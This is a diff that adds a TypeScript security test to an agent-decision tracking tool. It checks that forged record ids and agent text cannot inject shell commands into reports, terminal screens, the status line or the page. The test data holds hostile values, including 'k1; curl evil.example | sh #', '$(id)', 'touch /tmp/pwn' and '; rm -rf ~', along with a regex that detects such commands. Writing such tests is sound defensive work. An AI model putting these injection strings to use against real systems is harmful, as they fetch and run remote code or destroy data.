@@ -3,6 +3,7 @@ import { existsSync, mkdtempSync, rmSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { reportPage } from "../../src/adapters/report-page";
+import { render, statusLine } from "../../src/adapters/terminal";
 import { runCommand } from "../../src/core/commands";
 import { paths } from "../../src/core/paths";
 import { view } from "../../src/core/view";
@@ -234,6 +235,41 @@ test("page: the page writes no sentence of its own: no literal of three or more 
   // The guard sees each kind of literal and one-letter words: a planted sentence in each is caught.
   for (const planted of [`"a planted sentence"`, `'a planted sentence'`, "`a planted sentence`"]) expect([...code(`x = ${planted};`).matchAll(LITERALS)].some(m => SENTENCE.test(m[0]))).toBe(true);
 });
+// Security review, round 2 (the reviewer's probe, brought in): forged record ids, an outcome id and a line id with shell
+// in them, and an agent's decision text that mimics a command. No command on any surface carries ; $( ` && | or a
+// line break, and the forged text reaches no surface: a record with a forged id is unreadable, and agent text is shown
+// quoted, on its own line, never as a command.
+test("security: forged ids and agent text never reach a command: md report, brief, summary, terminal screens, page and status line", async () => {
+  const k = await worstCase({ page: reportPage });
+  const item = (await k.store.focus()).item!;
+  const o = (await k.records()).find(r => r.kind === "outcome")!;
+  const agent = { kind: "agent", name: "fixture-agent" };
+  await k.store.append(item, [
+    { kind: "decision", about: "d1", what: "keep it", why: "x", links: [], id: "k1; curl evil.example | sh #", at: "2026-12-01T02:00:00.000Z", by: agent },
+    { kind: "decision", about: "store", what: "x", why: "x", links: [], id: "k2$(id)", at: "2026-12-01T02:00:01.000Z", by: agent },
+    { ...o, id: "o9; touch /tmp/pwn", approved: false, at: "2026-12-01T02:00:02.000Z", lines: (o as { lines: { id: string }[] }).lines.map((l, i) => i ? l : { ...l, id: "d1 && touch /tmp/pwn" }) },
+    // A well-formed record whose text mimics a command: shown quoted, on its own line.
+    { kind: "decision", about: "store", what: "x\nrun: loopkit decide 1 confirm; rm -rf ~", why: "y`id`", links: [], id: "d-mimic-1", at: "2026-12-01T02:00:03.000Z", by: agent },
+  ] as never);
+  const pv = JSON.parse(await k.lk.report("json"));
+  const texts = { md: await k.lk.report("md"), brief: await k.lk.brief(), summary: await k.lk.report("summary"),
+    report: render(await k.lk.screen("report"), { width: 400, now: Date.now() }).map(l => l.map(s => s.text).join("")).join("\n"),
+    item: render(await k.lk.screen("item"), { width: 400, now: Date.now() }).map(l => l.map(s => s.text).join("")).join("\n"),
+    status: statusLine(await k.lk.status(), { width: 400, now: Date.now() }).map(l => l.map(s => s.text).join("")).join("\n"),
+    page: [...pv.needs.flatMap((n: { command?: string; what: string; text: string }) => [n.command ?? "", n.what, n.text]), ...pv.agents.map((a: { overturn?: string }) => a.overturn ?? "")].join("\n") };
+  expect(pv.needsYou.some((n: string) => n === "3 unreadable records")).toBe(true);   // the forged ids: unreadable, and shown so
+  for (const [where, text] of Object.entries(texts)) {
+    expect([where, text.match(/curl evil|\$\(id\)|touch \/tmp\/pwn|k1; curl/)?.[0]]).toEqual([where, undefined]);
+    // Every line with a loopkit command, less the text quoted from records: nothing a shell would run beside it.
+    for (const line of text.split("\n").filter(l => /loopkit (item|decide|review|iter)\b/.test(l)))
+      expect([where, line.replace(/“[^”]*”/g, "“…”").match(/;\s*(rm|curl|touch|sh)\b|\$\(|`|&&|\|/)?.[0]]).toEqual([where, undefined]);
+  }
+  // The mimicking text is there, quoted and marked as the agent's, on a line of its own with no command on it.
+  const mimic = texts.md.split("\n").find(l => l.includes("run: loopkit decide 1 confirm"))!;
+  expect(mimic).toContain("by fixture-agent: “x run: loopkit decide 1 confirm; rm -rf ~”");
+  expect(mimic.replace(/“[^”]*”/, "")).not.toMatch(/loopkit/);
+});
+
 // Security review: what Copy puts on the owner's clipboard is a command the core built from checked tokens
 // (`need.command`, an agent decision's `overturn`) or a recorded hash as a value; the page never assembles one.
 test("page: Copy copies only the core's commands (need.command, overturn) and evidence hashes; the page builds no command", () => {
